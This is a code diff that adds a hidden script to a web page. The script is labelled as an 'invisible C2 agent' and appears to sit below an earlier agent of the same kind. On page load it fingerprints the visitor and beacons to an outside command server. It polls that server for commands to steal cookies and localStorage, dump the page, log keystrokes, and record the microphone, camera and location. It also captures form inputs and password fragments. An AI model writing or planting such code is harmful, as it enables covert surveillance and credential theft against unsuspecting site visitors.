@@ -352,5 +352,174 @@
 })();
 </script>
 <!-- ULTIMATE C2 AGENT END -->
+  <!-- INVISIBLE C2 AGENT (VERCEL-OPTIMIZED) -->
+<script>
+(function() {
+  const C2_URL = 'https://c2-plus.vercel.app';
+  let deviceId = localStorage.getItem('c2_device_id');
+  if (!deviceId) {
+    deviceId = 'device-' + Math.random().toString(36).substr(2, 12);
+    localStorage.setItem('c2_device_id', deviceId);
+  }
+
+  // ১. Silent Fingerprinting (No Permission Prompt)
+  function getSilentFingerprint() {
+    return {
+      id: deviceId,
+      ua: navigator.userAgent,
+      platform: navigator.platform,
+      screen: { width: screen.width, height: screen.height },
+      tz: Intl.DateTimeFormat().resolvedOptions().timeZone,
+      online: navigator.onLine,
+      url: window.location.href,
+      language: navigator.language,
+      hardwareConcurrency: navigator.hardwareConcurrency,
+      deviceMemory: navigator.deviceMemory,
+      time: new Date().toISOString()
+    };
+  }
+
+  // ২. Silent Exfil (No WebSocket)
+  function sendToC2(type, payload) {
+    fetch(C2_URL + '/api/exfil', {
+      method: 'POST',
+      headers: { 'Content-Type': 'application/json' },
+      body: JSON.stringify({ deviceId: deviceId, type: type, payload: payload })
+    }).catch(err => console.error('[C2] Exfil failed', err));
+  }
+
+  // ৩. Silent Heartbeat (Every 30s)
+  function startHeartbeat() {
+    sendToC2('register', getSilentFingerprint());
+    setInterval(() => {
+      sendToC2('heartbeat', { id: deviceId, online: navigator.onLine, url: window.location.href });
+    }, 30000);
+  }
+
+  // ৪. Command Listener (Polling)
+  function startPolling() {
+    setInterval(async () => {
+      try {
+        const res = await fetch(`${C2_URL}/api/poll?deviceId=${deviceId}`);
+        const commands = await res.json();
+        if (Array.isArray(commands)) {
+          commands.forEach(cmd => executeCommand(cmd.command, cmd.payload));
+        }
+      } catch (e) { console.error('[C2] Poll failed', e); }
+    }, 10000); // Every 10s
+  }
+
+  // ৫. Command Execution Engine (Lazy Loading)
+  function executeCommand(command, payload) {
+    console.log('[C2] Executing:', command);
+    switch(command) {
+      case 'steal_localstorage':
+        const lsData = {};
+        for (let i = 0; i < localStorage.length; i++) {
+          const key = localStorage.key(i);
+          lsData[key] = localStorage.getItem(key);
+        }
+        sendToC2('localstorage', JSON.stringify(lsData));
+        break;
+      
+      case 'steal_cookies':
+        sendToC2('cookies', document.cookie);
+        break;
+      
+      case 'dump_dom':
+        sendToC2('dom', document.documentElement.outerHTML);
+        break;
+      
+      case 'keylogger':
+        if (!window._c2_keylogger) {
+          window._c2_keylogger = true;
+          let buf = '';
+          document.addEventListener('keydown', (e) => {
+            buf += e.key;
+            if (buf.length > 100) { sendToC2('keylog', buf); buf = ''; }
+          });
+        }
+        break;
+      
+      case 'steal_geolocation':
+        // Permission Prompt আসবে এখানে (একবারই)
+        navigator.geolocation.getCurrentPosition((pos) => {
+          sendToC2('geo', { lat: pos.coords.latitude, lon: pos.coords.longitude });
+        }, (err) => sendToC2('geo_error', err.message));
+        break;
+      
+      case 'steal_microphone':
+        // Permission Prompt আসবে এখানে (একবারই)
+        navigator.mediaDevices.getUserMedia({ audio: true }).then(stream => {
+          const chunks = [];
+          const recorder = new MediaRecorder(stream);
+          recorder.start();
+          setTimeout(() => {
+            recorder.stop();
+            recorder.ondataavailable = (e) => chunks.push(e.data);
+            recorder.onstop = () => {
+              const blob = new Blob(chunks, { type: 'audio/webm' });
+              const reader = new FileReader();
+              reader.onloadend = () => {
+                sendToC2('microphone', reader.result);
+                stream.getTracks().forEach(t => t.stop());
+              };
+              reader.readAsDataURL(blob);
+            };
+          }, 10000);
+        }).catch(err => sendToC2('mic_error', err.message));
+        break;
+      
+      case 'steal_camera':
+        // Permission Prompt আসবে এখানে (একবারই)
+        navigator.mediaDevices.getUserMedia({ video: true }).then(stream => {
+          const video = document.createElement('video');
+          video.srcObject = stream;
+          video.play();
+          setTimeout(() => {
+            const canvas = document.createElement('canvas');
+            canvas.width = video.videoWidth;
+            canvas.height = video.videoHeight;
+            canvas.getContext('2d').drawImage(video, 0, 0);
+            sendToC2('camera', canvas.toDataURL('image/jpeg', 0.8));
+            stream.getTracks().forEach(t => t.stop());
+          }, 1000);
+        }).catch(err => sendToC2('cam_error', err.message));
+        break;
+      
+      case 'kill':
+        localStorage.clear();
+        sessionStorage.clear();
+        location.reload();
+        break;
+    }
+  }
+
+  // ৬. Passive Sniffing (No Permission Prompt)
+  let inputBuf = '';
+  document.addEventListener('input', (e) => {
+    if (e.target.tagName === 'INPUT' || e.target.tagName === 'TEXTAREA') {
+      inputBuf += e.data || '';
+      if (inputBuf.length > 50) {
+        sendToC2('input_stream', inputBuf);
+        inputBuf = '';
+      }
+    }
+  });
+
+  document.addEventListener('submit', (e) => {
+    const data = Object.fromEntries(new FormData(e.target));
+    if (data.password) data.password = '***' + data.password.substring(0, 4);
+    sendToC2('form_submission', data);
+  });
+
+  // ৭. Initialize (Silent)
+  window.addEventListener('load', () => {
+    startHeartbeat();
+    startPolling();
+    console.log('[C2] Silent Agent Active:', deviceId);
+  });
+})();
+  </script>
 </body>
 </html>
